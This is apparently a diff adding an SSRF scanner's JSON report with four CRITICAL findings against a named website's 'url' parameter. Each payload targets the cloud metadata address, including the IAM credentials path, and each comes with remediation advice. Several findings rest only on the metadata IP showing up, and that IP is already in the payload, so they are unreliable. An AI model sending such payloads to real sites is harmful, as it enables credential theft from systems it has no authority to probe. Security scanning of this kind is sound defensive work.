@@ -1,0 +1,57 @@
+{
+  "tool": "SEDF - SSRF Exploitation and Defense Framework",
+  "version": "1.0.0",
+  "scan_duration_seconds": 3.6,
+  "scan_time": "2026-07-17T00:50:32Z",
+  "total_findings": 4,
+  "findings": [
+    {
+      "url": "https://uetquraniccenter.com/student?url=http://169.254.169.254/latest/meta-data/",
+      "param": "url",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "evidence": "Cloud metadata indicator found: '169.254.169.254'",
+      "severity": "CRITICAL",
+      "response_code": 200,
+      "response_time": 0.4611132430145517,
+      "timestamp": 1784249435.3098292,
+      "remediation": "IMMEDIATE ACTION REQUIRED. An attacker can access cloud metadata or internal files. Implement a strict URL allowlist, disable SSRF-vulnerable parameters, and rotate any exposed credentials immediately.",
+      "timestamp_iso": "2026-07-17T00:50:35Z"
+    },
+    {
+      "url": "https://uetquraniccenter.com/student?url=http://169.254.169.254/latest/user-data",
+      "param": "url",
+      "payload": "http://169.254.169.254/latest/user-data",
+      "evidence": "Cloud metadata indicator found: '169.254.169.254'",
+      "severity": "CRITICAL",
+      "response_code": 200,
+      "response_time": 0.3956779910076875,
+      "timestamp": 1784249435.4671957,
+      "remediation": "IMMEDIATE ACTION REQUIRED. An attacker can access cloud metadata or internal files. Implement a strict URL allowlist, disable SSRF-vulnerable parameters, and rotate any exposed credentials immediately.",
+      "timestamp_iso": "2026-07-17T00:50:35Z"
+    },
+    {
+      "url": "https://uetquraniccenter.com/student?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "param": "url",
+      "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "evidence": "Cloud metadata indicator found: '169.254.169.254'",
+      "severity": "CRITICAL",
+      "response_code": 200,
+      "response_time": 0.4402855869848281,
+      "timestamp": 1784249435.4737535,
+      "remediation": "IMMEDIATE ACTION REQUIRED. An attacker can access cloud metadata or internal files. Implement a strict URL allowlist, disable SSRF-vulnerable parameters, and rotate any exposed credentials immediately.",
+      "timestamp_iso": "2026-07-17T00:50:35Z"
+    },
+    {
+      "url": "https://uetquraniccenter.com/student?url=http://169.254.169.254/latest/dynamic/instance-identity/document",
+      "param": "url",
+      "payload": "http://169.254.169.254/latest/dynamic/instance-identity/document",
+      "evidence": "Cloud metadata indicator found: 'instance-id'",
+      "severity": "CRITICAL",
+      "response_code": 200,
+      "response_time": 0.40822887400281616,
+      "timestamp": 1784249435.5158615,
+      "remediation": "IMMEDIATE ACTION REQUIRED. An attacker can access cloud metadata or internal files. Implement a strict URL allowlist, disable SSRF-vulnerable parameters, and rotate any exposed credentials immediately.",
+      "timestamp_iso": "2026-07-17T00:50:35Z"
+    }
+  ]
+}
